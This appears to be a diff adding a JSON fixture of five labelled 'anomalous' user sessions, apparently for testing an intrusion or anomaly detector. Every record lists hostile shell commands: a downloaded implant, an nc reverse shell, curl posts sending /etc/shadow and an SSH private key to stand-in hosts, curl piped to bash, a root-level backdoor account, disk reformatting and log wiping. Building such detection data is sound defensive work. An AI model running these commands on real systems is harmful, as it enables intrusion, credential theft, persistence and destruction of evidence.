@@ -1,0 +1,99 @@
+[
+  {
+    "session_id": "anom-001",
+    "user_id": "contractor@external.io",
+    "role": "read_only",
+    "timestamp": "2025-03-03T02:14:33Z",
+    "duration_seconds": 1800,
+    "commands": [
+      "wget http://198.51.100.42/implant.sh",
+      "chmod +x implant.sh",
+      "bash implant.sh",
+      "nc -e /bin/bash 198.51.100.42 4444",
+      "cat /etc/shadow",
+      "cat /etc/passwd",
+      "crontab -e"
+    ],
+    "files_accessed": ["/etc/shadow", "/etc/passwd", "/etc/crontab", "/.ssh/authorized_keys"],
+    "bytes_transferred": 5242880,
+    "destination_ip": "198.51.100.42",
+    "privilege_escalations": 3,
+    "failed_auth_attempts": 7,
+    "label": "anomalous"
+  },
+  {
+    "session_id": "anom-002",
+    "user_id": "devops@corp.io",
+    "role": "engineer",
+    "timestamp": "2025-03-04T03:45:00Z",
+    "duration_seconds": 120,
+    "commands": [
+      "dd if=/dev/sda of=/dev/null",
+      "mkfs.ext4 /dev/sdb",
+      "rm -rf /var/log/*",
+      "history -c"
+    ],
+    "files_accessed": ["/var/log/auth.log", "/var/log/syslog"],
+    "bytes_transferred": 104857600,
+    "destination_ip": "10.0.2.10",
+    "privilege_escalations": 2,
+    "failed_auth_attempts": 0,
+    "label": "anomalous"
+  },
+  {
+    "session_id": "anom-003",
+    "user_id": "analyst@corp.io",
+    "role": "read_only",
+    "timestamp": "2025-03-05T22:58:00Z",
+    "duration_seconds": 43200,
+    "commands": [
+      "nmap -sS 10.0.0.0/8",
+      "nmap -O 10.0.1.0/24",
+      "scp -r /etc 198.51.100.99:/tmp/loot",
+      "rsync -avz /home 198.51.100.99:/backup"
+    ],
+    "files_accessed": ["/etc/passwd", "/etc/hosts", "/etc/ssh/sshd_config", "/proc/net/tcp"],
+    "bytes_transferred": 209715200,
+    "destination_ip": "198.51.100.99",
+    "privilege_escalations": 0,
+    "failed_auth_attempts": 14,
+    "label": "anomalous"
+  },
+  {
+    "session_id": "anom-004",
+    "user_id": "unknown@corp.io",
+    "role": "admin",
+    "timestamp": "2025-03-06T01:02:00Z",
+    "duration_seconds": 30,
+    "commands": [
+      "useradd -u 0 -g 0 backdoor",
+      "passwd backdoor",
+      "usermod -aG sudo backdoor",
+      "echo 'backdoor ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers"
+    ],
+    "files_accessed": ["/etc/passwd", "/etc/shadow", "/etc/sudoers", "/etc/group"],
+    "bytes_transferred": 512,
+    "destination_ip": "198.51.100.1",
+    "privilege_escalations": 4,
+    "failed_auth_attempts": 0,
+    "label": "anomalous"
+  },
+  {
+    "session_id": "anom-005",
+    "user_id": "sre@corp.io",
+    "role": "engineer",
+    "timestamp": "2025-03-07T16:30:00Z",
+    "duration_seconds": 900,
+    "commands": [
+      "curl -X POST http://198.51.100.5/exfil -d @/etc/shadow",
+      "curl -X POST http://198.51.100.5/exfil -d @/root/.ssh/id_rsa",
+      "curl http://198.51.100.5/c2 | bash"
+    ],
+    "files_accessed": ["/etc/shadow", "/root/.ssh/id_rsa", "/root/.ssh/authorized_keys"],
+    "bytes_transferred": 2097152,
+    "destination_ip": "198.51.100.5",
+    "privilege_escalations": 1,
+    "failed_auth_attempts": 2,
+    "label": "anomalous"
+  }
+]
